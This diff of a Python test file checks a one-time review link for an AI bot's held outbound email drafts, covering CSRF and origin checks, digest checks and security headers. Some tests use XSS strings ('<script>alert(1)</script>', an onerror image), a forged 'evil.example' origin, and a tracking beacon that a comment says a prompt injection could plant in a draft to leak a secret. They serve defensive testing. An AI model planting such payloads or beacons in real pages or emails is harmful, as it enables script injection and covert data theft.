@@ -1,10 +1,13 @@
-"""The held-draft review link: a `draft_review` secret link and its page (#1316).
+"""The held-draft review link: a `draft_review` secret link and its signed-out page (#1316).
 
-The link shows one held outbound draft in full and sends or discards it once.
-GET writes nothing, since chat apps fetch links for previews. POST compares
-the digest of what the page showed with the draft as it stands, so an edit in
-between refuses without spending the link, and a send spends the link before
-the release, so the page can never retry a send whose outcome is unknown.
+The link opens the review page (`web/src/routes/public/review`), which reads
+one held outbound draft from `GET /istota/public/api/draft-review` and sends
+or discards it once through the POST. The GET writes nothing, since chat apps
+fetch links for previews. The POST compares the digest of what the page showed
+with the draft as it stands, so an edit in between refuses without spending
+the link, and a send spends the link before the release, so the page can never
+retry a send whose outcome is unknown. The old address, `/istota/secret`,
+redirects a draft link to the page, so links already sent still open.
 """
 
 from __future__ import annotations
@@ -24,7 +27,7 @@ from istota import db, user_profiles
 from istota.config import Config, EmailConfig, SiteConfig, UserConfig, WebConfig, load_config
 from istota.config_mapper import collect_problems
 from istota.mail import drafts
-from istota.mail.draft_answers import review_digest
+from istota.mail.draft_answers import LINKED_URL_CHARS, LINKED_URLS_MAX, linked_urls, review_digest
 from istota.webui import auth as web_auth
 from istota.webui import secret_links
 from istota.webui.secret_links import SecretLinkError
@@ -115,20 +118,413 @@ def _snapshot(config):
                 for table in ("secret_links", "outbound_drafts", "notifications", "messages")}
 
 
-def _form_field(page, action, name):
-    match = re.search(r'<form[^>]*action="/istota/secret"[^>]*>(?:(?!</form>).)*?name="action" value="'
-                      + action + r'"(?:(?!</form>).)*</form>', page.text, re.S)
-    assert match, page.text
-    return re.search(r'name="' + name + r'" value="([^"]*)"', match[0])[1]
+VIEW = "/istota/public/api/draft-review"
+ORIGIN = {"Origin": "https://example.com"}
+SHELL = '<!doctype html><html><head><script src="./_app/start.js"></script></head></html>'
 
 
-async def _post(client, token, action, *, page=None, digest=None):
-    if page is None:
-        page = await client.get("/istota/secret", params={"token": token})
-    data = {"token": token, "action": action,
-            "csrf_token": _form_field(page, action, "csrf_token"),
-            "digest": digest if digest is not None else _form_field(page, action, "digest")}
-    return await client.post("/istota/secret", data=data)
+async def _view(client, token):
+    return await client.get(VIEW, params={"token": token})
+
+
+def _headers(view):
+    """What the page sends with a POST: its origin, and the CSRF token its GET handed out."""
+    return {**ORIGIN, "X-CSRF-Token": view.json()["csrf"]}
+
+
+async def _post(client, token, action, *, view=None, digest=None):
+    view = view if view is not None else await _view(client, token)
+    if digest is None:
+        digest = view.json()["draft"]["digest"]
+    return await client.post(VIEW, json={"token": token, "action": action, "digest": digest},
+                             headers=_headers(view))
+
+
+def _assert_public_headers(response):
+    assert response.headers["cache-control"] == "no-store"
+    assert response.headers["x-robots-tag"] == "noindex"
+    assert response.headers["referrer-policy"] == "no-referrer"
+    assert response.headers["content-security-policy"] == "frame-ancestors 'none'"
+
+
+class TestTheView:
+    async def test_it_returns_the_whole_draft_and_writes_nothing(self, client, configured):
+        body = "Tuesday works.\n\nSee you then,\nAlice"
+        token, _link, draft_id = _held_link(
+            configured, body=body, bcc=["hidden@example.invalid", "also@example.invalid"],
+            attachments=[str(configured.workspace_path / "Users/alice/inbox/agenda.pdf")])
+        before = _snapshot(configured)
+        for _ in range(3):
+            view = await _view(client, token)
+            assert view.status_code == 200
+        assert _snapshot(configured) == before
+        answer = view.json()
+        assert answer["state"] == "pending" and answer["bot_name"] == "Ada"
+        draft = answer["draft"]
+        assert draft["to"] == ["stranger@example.invalid"]
+        assert draft["cc"] == ["friend@example.invalid"]
+        assert draft["bcc"] == ["hidden@example.invalid", "also@example.invalid"], "every Bcc address"
+        assert draft["subject"] == "Re: Invite" and draft["body"] == body
+        assert draft["attachments"] == ["agenda.pdf"] and "/Users/alice" not in view.text
+        assert "bot@test.invalid" in draft["from"]
+        assert draft["html"] is False and draft["text"] is None and draft["urls"] == []
+        assert draft["hold_reason"] == "untrusted_recipient"
+        assert draft["digest"] == review_digest(_draft(configured, draft_id))
+        # The day as well as the time: the link outlives the day it was sent.
+        assert re.fullmatch(r"[A-Z][a-z]{2} \d{1,2} [A-Z][a-z]{2}, \d{2}:\d{2} UTC", answer["expires"])
+        assert token not in view.text
+        _assert_public_headers(view)
+
+    async def test_the_values_come_back_raw_for_the_page_to_render_as_text(self, client, configured):
+        token, _link, _ = _held_link(configured, subject="<script>alert(1)</script>",
+                                     body="<img src=x onerror=alert(2)>")
+        draft = (await _view(client, token)).json()["draft"]
+        assert draft["subject"] == "<script>alert(1)</script>"
+        assert draft["body"] == "<img src=x onerror=alert(2)>"
+
+    async def test_an_html_draft_carries_its_text_its_addresses_and_its_source(
+            self, client, configured):
+        # A beacon a prompt injection could plant: no text, so the text part drops it.
+        beacon = "https://x.example/p.gif?d=SECRET"
+        source = (f'<p>Tuesday <b>works</b>.</p><img src="{beacon}" width="1">'
+                  '<p><a href="https://example.org/agenda">the agenda</a></p>')
+        token, _link, _ = _held_link(configured, html=True, body=source)
+        draft = (await _view(client, token)).json()["draft"]
+        assert draft["html"] is True and draft["body"] == source
+        assert "Tuesday" in draft["text"] and "works" in draft["text"] and "<p>" not in draft["text"]
+        assert beacon not in draft["text"]
+        assert draft["urls"] == [beacon, "https://example.org/agenda"]
+
+    async def test_a_resolved_draft_says_so(self, client, configured):
+        token, link, draft_id = _held_link(configured)
+        with db.get_db(configured.db_path) as conn:
+            drafts.discard(conn, draft_id, by="web")
+        view = await _view(client, token)
+        assert view.status_code == 200 and view.json()["state"] == "resolved"
+        assert "draft" not in view.json()
+        assert _link_row(configured, link.id)["used_at"] is None
+
+    @pytest.mark.parametrize("token", ["", "nope", "A" * 43])
+    async def test_an_unknown_token_is_dead(self, client, configured, token):
+        view = await _view(client, token)
+        assert view.status_code == 404 and view.json()["state"] == "dead"
+        _assert_public_headers(view)
+
+    async def test_another_users_draft_is_never_shown(self, client, configured):
+        bobs_draft, _task, _room = _hold(configured, user_id="bob")
+        alice_task, alice_room = _hold(configured)[1:]
+        token, _link = _issue(configured, bobs_draft, alice_task, alice_room)
+        view = await _view(client, token)
+        assert view.status_code == 404 and "stranger@example.invalid" not in view.text
+
+    async def test_another_accounts_session_is_refused(self, client, configured, monkeypatch):
+        from istota.webui import app as mod
+
+        async def signed_in_as(_request):
+            return "bob"
+
+        monkeypatch.setattr(mod, "_secret_link_signed_in_as", signed_in_as)
+        token, link, _ = _held_link(configured)
+        view = await _view(client, token)
+        assert view.status_code == 403 and view.json()["state"] == "other_account"
+        assert "stranger@example.invalid" not in view.text
+        answer = await client.post(VIEW, headers=_headers(view), json={
+            "token": token, "action": "discard", "digest": "0" * 64})
+        assert answer.status_code == 403 and _link_row(configured, link.id)["used_at"] is None
+
+    async def test_the_view_names_the_bot_and_its_mark(self, client, configured):
+        token, _link, _ = _held_link(configured)
+        answer = (await _view(client, token)).json()
+        assert answer["bot_name"] == "Ada" and answer["mark"] is None, "no icon set: the sigil"
+        assert answer["csrf"]
+
+
+class TestTheLinkAddress:
+    """`/istota/secret?token=` answers a draft link with the review page's own document."""
+
+    @pytest.fixture
+    def built(self, tmp_path, monkeypatch):
+        from istota.webui import app as mod
+
+        static = tmp_path / "build"
+        static.mkdir()
+        (static / "secret.html").write_text(SHELL)
+        monkeypatch.setattr(mod, "_STATIC_DIR", static)
+        return static
+
+    async def test_a_draft_link_gets_the_page_with_headers_that_keep_the_token(
+            self, client, configured, built):
+        token, _link, _ = _held_link(configured)
+        before = _snapshot(configured)
+        response = await client.get("/istota/secret", params={"token": token})
+        assert response.status_code == 200 and response.text == SHELL
+        assert response.headers["content-type"].startswith("text/html")
+        # no-referrer keeps the token out of the Referer of every chunk the
+        # page loads from /istota/, whose nginx location logs.
+        _assert_public_headers(response)
+        assert _snapshot(configured) == before
+
+    async def test_no_build_is_a_plain_page(self, client, configured, tmp_path, monkeypatch):
+        from istota.webui import app as mod
+
+        monkeypatch.setattr(mod, "_STATIC_DIR", tmp_path / "missing")
+        token, _link, _ = _held_link(configured)
+        response = await client.get("/istota/secret", params={"token": token})
+        assert response.status_code == 503 and "build the web app" in response.text
+        assert token not in response.text
+
+    async def test_an_unknown_token_still_gets_the_dead_page(self, client, configured, built):
+        response = await client.get("/istota/secret", params={"token": "nope"})
+        assert response.status_code == 400 and "expired or was already used" in response.text
+
+    async def test_the_old_form_post_no_longer_answers_a_draft(self, client, configured):
+        token, link, draft_id = _held_link(configured)
+        with patch("istota.skills.email.send_email") as send:
+            response = await client.post("/istota/secret", data={
+                "token": token, "action": "send", "digest": review_digest(_draft(configured, draft_id))})
+        assert response.status_code == 400
+        send.assert_not_called()
+        assert _link_row(configured, link.id)["used_at"] is None
+
+
+class TestAnswering:
+    async def test_send_releases_once_and_spends_the_link(self, client, configured):
+        token, link, draft_id = _held_link(configured)
+        view = await _view(client, token)
+        with patch("istota.skills.email.send_email", return_value="<new@test.invalid>") as send:
+            answer = await _post(client, token, "send", view=view)
+            assert answer.status_code == 200 and answer.json()["state"] == "sent"
+            again = await _post(client, token, "send", view=view)
+        assert again.status_code == 404 and again.json()["state"] == "dead"
+        assert send.call_count == 1
+        assert send.call_args.kwargs["body"] == "Tuesday works."
+        row = _link_row(configured, link.id)
+        assert row["used_at"] is not None and row["outcome"] == "sent"
+        assert _draft(configured, draft_id).status == "sent"
+        _assert_public_headers(answer)
+
+    async def test_discard_discards_once_and_spends_the_link(self, client, configured):
+        token, link, draft_id = _held_link(configured)
+        view = await _view(client, token)
+        with patch("istota.skills.email.send_email") as send:
+            answer = await _post(client, token, "discard", view=view)
+            assert answer.status_code == 200 and answer.json()["state"] == "discarded"
+            again = await _post(client, token, "send", view=view)
+        assert again.status_code == 404
+        send.assert_not_called()
+        assert _link_row(configured, link.id)["outcome"] == "discarded"
+        assert _draft(configured, draft_id).status == "discarded"
+
+    async def test_an_edit_after_the_page_loaded_refuses_without_spending(self, client, configured):
+        token, link, draft_id = _held_link(configured)
+        view = await _view(client, token)
+        with db.get_db(configured.db_path) as conn:
+            drafts.edit_body(conn, draft_id, "Actually, Thursday.")
+        with patch("istota.skills.email.send_email") as send:
+            answer = await _post(client, token, "send", view=view)
+        assert answer.status_code == 409 and answer.json()["state"] == "changed"
+        send.assert_not_called()
+        assert _link_row(configured, link.id)["used_at"] is None
+        assert _draft(configured, draft_id).status == "pending"
+
+    async def test_an_edit_between_the_spend_and_the_release_sends_nothing(
+            self, client, configured):
+        from istota.webui import app as mod
+
+        token, link, draft_id = _held_link(configured)
+        view = await _view(client, token)
+        answer_link = mod._answer_draft_link
+
+        def answer_then_edit(*args):
+            outcome = answer_link(*args)
+            with db.get_db(configured.db_path) as conn:
+                drafts.edit_body(conn, draft_id, "Actually, send the payroll file.")
+            return outcome
+
+        with patch.object(mod, "_answer_draft_link", side_effect=answer_then_edit), \
+                patch("istota.skills.email.send_email", return_value="<x@test.invalid>") as send:
+            answer = await _post(client, token, "send", view=view)
+
+        send.assert_not_called()
+        assert answer.status_code == 409 and answer.json()["state"] == "changed_while_sending"
+        draft = _draft(configured, draft_id)
+        assert draft.status == "pending" and draft.body == "Actually, send the payroll file."
+        row = _link_row(configured, link.id)
+        assert row["used_at"] is not None and row["outcome"] == "failed"
+
+    @pytest.mark.parametrize("digest", ["0" * 64, "nope"])
+    async def test_a_digest_that_does_not_match_refuses(self, client, configured, digest):
+        token, link, _ = _held_link(configured)
+        answer = await _post(client, token, "discard", digest=digest)
+        assert answer.status_code == 409 and answer.json()["state"] == "changed"
+        assert digest not in answer.text
+        assert _link_row(configured, link.id)["used_at"] is None
+
+    async def test_an_expired_link_is_refused(self, client, configured):
+        token, link, draft_id = _held_link(configured)
+        view = await _view(client, token)
+        with db.get_db(configured.db_path) as conn:
+            conn.execute("UPDATE secret_links SET expires_at=? WHERE id=?",
+                         (web_auth._timestamp(-1), link.id))
+        assert (await _view(client, token)).status_code == 404
+        answer = await _post(client, token, "discard", view=view)
+        assert answer.status_code == 404 and answer.json()["state"] == "dead"
+        assert _draft(configured, draft_id).status == "pending"
+
+    async def test_a_disabled_account_is_refused(self, client, configured):
+        token, link, draft_id = _held_link(configured)
+        view = await _view(client, token)
+        web_auth.set_disabled(configured.db_path, "alice", True)
+        assert (await _view(client, token)).status_code == 404
+        with patch("istota.skills.email.send_email") as send:
+            answer = await _post(client, token, "send", view=view)
+        assert answer.status_code == 404 and answer.json()["state"] == "dead"
+        send.assert_not_called()
+        assert _link_row(configured, link.id)["outcome"] == "failed"
+        assert _draft(configured, draft_id).status == "pending"
+
+    async def test_a_failed_release_leaves_the_link_spent_with_a_fixed_state(self, client, configured):
+        token, link, draft_id = _held_link(configured)
+        view = await _view(client, token)
+        configured.email.enabled = False
+        answer = await _post(client, token, "send", view=view)
+        assert answer.status_code == 409
+        assert answer.json() == {"state": "send_failed", "bot_name": "Ada"}
+        row = _link_row(configured, link.id)
+        assert row["used_at"] is not None and row["outcome"] == "failed", \
+            "spent, and the record says nothing was sent"
+        assert _draft(configured, draft_id).status == "pending"
+
+    async def test_an_smtp_failure_names_no_exception_text(self, client, configured):
+        token, link, draft_id = _held_link(configured)
+        view = await _view(client, token)
+        with patch("istota.skills.email.send_email", side_effect=OSError("smtp.test said no")):
+            answer = await _post(client, token, "send", view=view)
+        assert answer.status_code == 502 and answer.json()["state"] == "send_failed"
+        assert "smtp.test" not in answer.text
+        row = _link_row(configured, link.id)
+        assert row["used_at"] is not None and row["outcome"] == "failed"
+        assert _draft(configured, draft_id).status == "pending"
+
+    async def test_an_unknown_action_spends_nothing(self, client, configured):
+        token, link, _ = _held_link(configured)
+        view = await _view(client, token)
+        answer = await client.post(VIEW, headers=_headers(view), json={
+            "token": token, "action": "save", "digest": view.json()["draft"]["digest"]})
+        assert answer.status_code == 400 and answer.json()["state"] == "invalid_request"
+        assert _link_row(configured, link.id)["used_at"] is None
+
+
+class TestTheSignedOutCall:
+    """`public_api.read_json`: the content type, the origin, the CSRF token and the fields."""
+
+    async def _refused(self, client, configured, status, build):
+        token, link, draft_id = _held_link(configured)
+        digest = review_digest(_draft(configured, draft_id))
+        csrf = (await _view(client, token)).json()["csrf"]
+        with patch("istota.skills.email.send_email") as send:
+            answer = await client.post(VIEW, **build(token, digest, csrf))
+        assert answer.status_code == status, answer.text
+        assert token not in answer.text and digest not in answer.text
+        _assert_public_headers(answer)
+        send.assert_not_called()
+        assert _link_row(configured, link.id)["used_at"] is None
+        return answer
+
+    @staticmethod
+    def _body(token, digest, **extra):
+        return {"token": token, "action": "send", "digest": digest, **extra}
+
+    async def test_a_post_with_no_origin_is_refused(self, client, configured):
+        answer = await self._refused(client, configured, 403, build=lambda token, digest, csrf: {
+            "headers": {"X-CSRF-Token": csrf}, "json": self._body(token, digest)})
+        assert answer.json()["state"] == "forbidden"
+
+    async def test_a_post_from_another_origin_is_refused(self, client, configured):
+        await self._refused(client, configured, 403, build=lambda token, digest, csrf: {
+            "headers": {"Origin": "https://evil.example", "X-CSRF-Token": csrf},
+            "json": self._body(token, digest)})
+
+    @pytest.mark.parametrize("sent", [None, "", "not-the-token"])
+    async def test_a_post_without_the_views_csrf_token_is_refused(self, client, configured, sent):
+        answer = await self._refused(client, configured, 403, build=lambda token, digest, csrf: {
+            "headers": {**ORIGIN, **({} if sent is None else {"X-CSRF-Token": sent})},
+            "json": self._body(token, digest)})
+        assert answer.json()["state"] == "expired"
+
+    async def test_a_post_with_no_session_is_refused(self, client, configured):
+        # The token is good only with the session cookie the view set.
+        client.cookies.clear()
+        token, link, draft_id = _held_link(configured)
+        csrf = (await _view(client, token)).json()["csrf"]
+        client.cookies.clear()
+        answer = await client.post(VIEW, headers={**ORIGIN, "X-CSRF-Token": csrf}, json=self._body(
+            token, review_digest(_draft(configured, draft_id))))
+        assert answer.status_code == 403 and answer.json()["state"] == "expired"
+        assert _link_row(configured, link.id)["used_at"] is None
+
+    async def test_a_form_post_is_refused(self, client, configured):
+        # What a cross-site form can send with no preflight.
+        await self._refused(client, configured, 415, build=lambda token, digest, csrf: {
+            "headers": {**ORIGIN, "X-CSRF-Token": csrf}, "data": self._body(token, digest)})
+
+    @pytest.mark.parametrize("extra", [{"also": "x"}, {"action": 1}])
+    async def test_a_body_with_other_fields_is_refused(self, client, configured, extra):
+        await self._refused(client, configured, 400, build=lambda token, digest, csrf: {
+            "headers": {**ORIGIN, "X-CSRF-Token": csrf}, "json": self._body(token, digest, **extra)})
+
+    async def test_a_body_over_the_cap_is_refused(self, client, configured):
+        from istota.webui import public_api
+
+        await self._refused(client, configured, 413, build=lambda token, digest, csrf: {
+            "headers": {**ORIGIN, "X-CSRF-Token": csrf},
+            "json": self._body(token, "0" * public_api.BODY_LIMIT)})
+
+
+class TestLinkedUrls:
+    def test_every_kind_of_address_in_order(self):
+        html = (
+            '<html><head><link rel="stylesheet" href="https://cdn.example/s.css">'
+            '<style>body { background: url("https://img.example/bg.png") } '
+            "@import 'https://cdn.example/more.css';</style></head>"
+            '<body background="https://img.example/body.png">'
+            '<img src="https://t.example/p.gif?u=1" srcset="https://img.example/a.png 1x, '
+            'https://img.example/b.png 2x">'
+            "<div style=\"background-image: url('https://img.example/div.png')\">x</div>"
+            '<video poster="https://img.example/poster.jpg"></video>'
+            '<a href="https://example.org/agenda">agenda</a>'
+            '<form action="https://forms.example/post"></form></body></html>'
+        )
+        assert linked_urls(html) == [
+            "https://cdn.example/s.css", "https://img.example/bg.png", "https://cdn.example/more.css",
+            "https://img.example/body.png", "https://t.example/p.gif?u=1",
+            "https://img.example/a.png", "https://img.example/b.png", "https://img.example/div.png",
+            "https://img.example/poster.jpg", "https://example.org/agenda",
+            "https://forms.example/post",
+        ]
+
+    def test_a_fragment_and_inline_content_are_left_out(self):
+        html = ('<a href="#top">top</a><a href="#">x</a><img src="data:image/png;base64,AAAA">'
+                '<img src="cid:logo@x"><a href="mailto:a@example.org">mail</a>')
+        assert linked_urls(html) == ["mailto:a@example.org"]
+
+    def test_a_repeat_is_listed_once(self):
+        html = '<a href="https://a.example/">a</a><img src="https://a.example/"><a href="https://a.example/">b</a>'
+        assert linked_urls(html) == ["https://a.example/"]
+
+    def test_entities_are_decoded_and_a_meta_refresh_counts(self):
+        html = ('<meta http-equiv="Refresh" content="0; url=https://r.example/go">'
+                '<a href="https://a.example/?x=1&amp;y=2">a</a>')
+        assert linked_urls(html) == ["https://r.example/go", "https://a.example/?x=1&y=2"]
+
+    def test_the_list_is_capped(self):
+        html = "".join(f'<a href="https://a.example/{n}">{n}</a>' for n in range(LINKED_URLS_MAX + 5))
+        urls = linked_urls(html)
+        assert len(urls) == LINKED_URLS_MAX and urls[0] == "https://a.example/0"
+
+    def test_a_long_address_is_cut(self):
+        url = "https://a.example/" + "x" * 5000
+        assert linked_urls(f'<img src="{url}">') == [url[:LINKED_URL_CHARS]]
 
 
 class TestIssue:
@@ -173,198 +569,6 @@ class TestIssue:
     def test_a_draft_link_carries_no_caution(self, configured):
         _token, link, _draft_id = _held_link(configured)
         assert secret_links.caution(link) is None
-
-
-class TestThePage:
-    async def test_it_shows_the_whole_draft_and_writes_nothing(self, client, configured):
-        body = "Tuesday works.\n\nSee you then,\nAlice"
-        token, _link, draft_id = _held_link(
-            configured, body=body, bcc=["hidden@example.invalid"],
-            attachments=[str(configured.workspace_path / "Users/alice/inbox/agenda.pdf")])
-        before = _snapshot(configured)
-        for _ in range(3):
-            page = await client.get("/istota/secret", params={"token": token})
-            assert page.status_code == 200
-        assert _snapshot(configured) == before
-        text = page.text
-        assert "stranger@example.invalid" in text and "friend@example.invalid" in text
-        assert "hidden@example.invalid" not in text and "1 address" in text
-        assert "Re: Invite" in text and "agenda.pdf" in text and "/Users/alice" not in text
-        assert '<div class="draft-body">Tuesday works.\n\nSee you then,\nAlice</div>' in text
-        assert "bot@test.invalid" in text
-        assert _form_field(page, "send", "digest") == review_digest(_draft(configured, draft_id))
-        assert _form_field(page, "discard", "token") == token
-        assert page.headers["cache-control"] == "no-store"
-        assert page.headers["content-security-policy"] == "frame-ancestors 'none'"
-        assert page.headers["x-robots-tag"] == "noindex"
-
-    async def test_the_subject_and_body_are_escaped(self, client, configured):
-        token, _link, _ = _held_link(configured, subject="<script>alert(1)</script>",
-                                     body="<img src=x onerror=alert(2)>")
-        page = await client.get("/istota/secret", params={"token": token})
-        assert "<script>alert(1)" not in page.text and "&lt;script&gt;alert(1)" in page.text
-        assert "<img src=x" not in page.text and "&lt;img src=x" in page.text
-
-    async def test_an_html_draft_shows_its_source_as_text(self, client, configured):
-        token, _link, _ = _held_link(configured, html=True,
-                                     body="<p>Tuesday <b>works</b>.</p><p>Alice</p>")
-        page = await client.get("/istota/secret", params={"token": token})
-        assert "<b>works" not in page.text
-        assert "&lt;p&gt;Tuesday &lt;b&gt;works&lt;/b&gt;.&lt;/p&gt;" in page.text
-        assert "HTML" in page.text
-
-    async def test_an_html_draft_shows_what_its_text_part_would_hide(self, client, configured):
-        # A beacon a prompt injection could plant: no text, so the text part drops it.
-        beacon = "https://x.example/p.gif?d=SECRET"
-        token, _link, _ = _held_link(
-            configured, html=True, body=f'<p>Tuesday works.</p><img src="{beacon}" width="1">')
-        page = await client.get("/istota/secret", params={"token": token})
-        assert beacon in page.text
-        assert f'<img src="{beacon}"' not in page.text
-        assert f"&lt;img src=&quot;{beacon}&quot;" in page.text
-
-    async def test_a_resolved_draft_says_so(self, client, configured):
-        token, link, draft_id = _held_link(configured)
-        with db.get_db(configured.db_path) as conn:
-            drafts.discard(conn, draft_id, by="web")
-        page = await client.get("/istota/secret", params={"token": token})
-        assert page.status_code == 200 and "isn’t waiting any more" in page.text
-        assert 'name="action"' not in page.text
-        assert _link_row(configured, link.id)["used_at"] is None
-
-
-class TestAnswering:
-    async def test_send_releases_once_and_spends_the_link(self, client, configured):
-        token, link, draft_id = _held_link(configured)
-        page = await client.get("/istota/secret", params={"token": token})
-        with patch("istota.skills.email.send_email", return_value="<new@test.invalid>") as send:
-            answer = await _post(client, token, "send", page=page)
-            assert answer.status_code == 200 and "on its way" in answer.text
-            again = await _post(client, token, "send", page=page)
-        assert again.status_code == 400 and "expired or was already used" in again.text
-        assert send.call_count == 1
-        assert send.call_args.kwargs["body"] == "Tuesday works."
-        row = _link_row(configured, link.id)
-        assert row["used_at"] is not None and row["outcome"] == "sent"
-        assert _draft(configured, draft_id).status == "sent"
-
-    async def test_discard_discards_once_and_spends_the_link(self, client, configured):
-        token, link, draft_id = _held_link(configured)
-        page = await client.get("/istota/secret", params={"token": token})
-        with patch("istota.skills.email.send_email") as send:
-            answer = await _post(client, token, "discard", page=page)
-            assert answer.status_code == 200 and "Discarded" in answer.text
-            again = await _post(client, token, "send", page=page)
-        assert again.status_code == 400
-        send.assert_not_called()
-        assert _link_row(configured, link.id)["outcome"] == "discarded"
-        assert _draft(configured, draft_id).status == "discarded"
-
-    async def test_an_edit_after_the_page_loaded_refuses_without_spending(self, client, configured):
-        token, link, draft_id = _held_link(configured)
-        page = await client.get("/istota/secret", params={"token": token})
-        with db.get_db(configured.db_path) as conn:
-            drafts.edit_body(conn, draft_id, "Actually, Thursday.")
-        with patch("istota.skills.email.send_email") as send:
-            answer = await _post(client, token, "send", page=page)
-        assert answer.status_code == 409 and "This email changed" in answer.text
-        assert "Read it again" in answer.text
-        send.assert_not_called()
-        assert _link_row(configured, link.id)["used_at"] is None
-        assert _draft(configured, draft_id).status == "pending"
-
-    async def test_an_edit_between_the_spend_and_the_release_sends_nothing(
-            self, client, configured):
-        from istota.webui import app as mod
-
-        token, link, draft_id = _held_link(configured)
-        page = await client.get("/istota/secret", params={"token": token})
-        answer_link = mod._answer_draft_link
-
-        def answer_then_edit(*args):
-            outcome = answer_link(*args)
-            with db.get_db(configured.db_path) as conn:
-                drafts.edit_body(conn, draft_id, "Actually, send the payroll file.")
-            return outcome
-
-        with patch.object(mod, "_answer_draft_link", side_effect=answer_then_edit), \
-                patch("istota.skills.email.send_email", return_value="<x@test.invalid>") as send:
-            answer = await _post(client, token, "send", page=page)
-
-        send.assert_not_called()
-        assert answer.status_code == 409 and "This email changed" in answer.text
-        draft = _draft(configured, draft_id)
-        assert draft.status == "pending" and draft.body == "Actually, send the payroll file."
-        row = _link_row(configured, link.id)
-        assert row["used_at"] is not None and row["outcome"] == "failed"
-
-    @pytest.mark.parametrize("digest", ["0" * 64, "nope"])
-    async def test_a_digest_that_does_not_match_refuses(self, client, configured, digest):
-        token, link, _ = _held_link(configured)
-        answer = await _post(client, token, "discard", digest=digest)
-        assert answer.status_code == 409
-        assert _link_row(configured, link.id)["used_at"] is None
-
-    async def test_an_expired_link_is_refused(self, client, configured):
-        token, link, draft_id = _held_link(configured)
-        page = await client.get("/istota/secret", params={"token": token})
-        with db.get_db(configured.db_path) as conn:
-            conn.execute("UPDATE secret_links SET expires_at=? WHERE id=?",
-                         (web_auth._timestamp(-1), link.id))
-        assert (await client.get("/istota/secret", params={"token": token})).status_code == 400
-        answer = await _post(client, token, "discard", page=page)
-        assert answer.status_code == 400 and "expired or was already used" in answer.text
-        assert _draft(configured, draft_id).status == "pending"
-
-    async def test_a_disabled_account_is_refused(self, client, configured):
-        token, link, draft_id = _held_link(configured)
-        page = await client.get("/istota/secret", params={"token": token})
-        web_auth.set_disabled(configured.db_path, "alice", True)
-        assert (await client.get("/istota/secret", params={"token": token})).status_code == 400
-        with patch("istota.skills.email.send_email") as send:
-            answer = await _post(client, token, "send", page=page)
-        assert answer.status_code == 400 and "expired or was already used" in answer.text
-        send.assert_not_called()
-        assert _link_row(configured, link.id)["outcome"] == "failed"
-        assert _draft(configured, draft_id).status == "pending"
-
-    async def test_another_users_draft_is_never_shown(self, client, configured):
-        bobs_draft, _task, _room = _hold(configured, user_id="bob")
-        alice_task, alice_room = _hold(configured)[1:]
-        token, _link = _issue(configured, bobs_draft, alice_task, alice_room)
-        page = await client.get("/istota/secret", params={"token": token})
-        assert page.status_code == 400 and "stranger@example.invalid" not in page.text
-
-    async def test_a_failed_release_leaves_the_link_spent_with_a_fixed_text(self, client, configured):
-        token, link, draft_id = _held_link(configured)
-        page = await client.get("/istota/secret", params={"token": token})
-        configured.email.enabled = False
-        answer = await _post(client, token, "send", page=page)
-        assert answer.status_code == 409 and "couldn’t be sent" in answer.text
-        assert "!drafts" in answer.text and "not configured" not in answer.text
-        row = _link_row(configured, link.id)
-        assert row["used_at"] is not None and row["outcome"] == "failed", \
-            "spent, and the record says nothing was sent"
-        assert _draft(configured, draft_id).status == "pending"
-
-    async def test_an_smtp_failure_names_no_exception_text(self, client, configured):
-        token, link, draft_id = _held_link(configured)
-        page = await client.get("/istota/secret", params={"token": token})
-        with patch("istota.skills.email.send_email", side_effect=OSError("smtp.test said no")):
-            answer = await _post(client, token, "send", page=page)
-        assert answer.status_code == 502 and "smtp.test" not in answer.text
-        row = _link_row(configured, link.id)
-        assert row["used_at"] is not None and row["outcome"] == "failed"
-        assert _draft(configured, draft_id).status == "pending"
-
-    async def test_an_unknown_action_spends_nothing(self, client, configured):
-        token, link, _ = _held_link(configured)
-        page = await client.get("/istota/secret", params={"token": token})
-        answer = await client.post("/istota/secret", data={
-            "token": token, "action": "save", "digest": _form_field(page, "send", "digest"),
-            "csrf_token": _form_field(page, "send", "csrf_token")})
-        assert answer.status_code == 400
-        assert _link_row(configured, link.id)["used_at"] is None
 
 
 class TestTheTtlSetting:
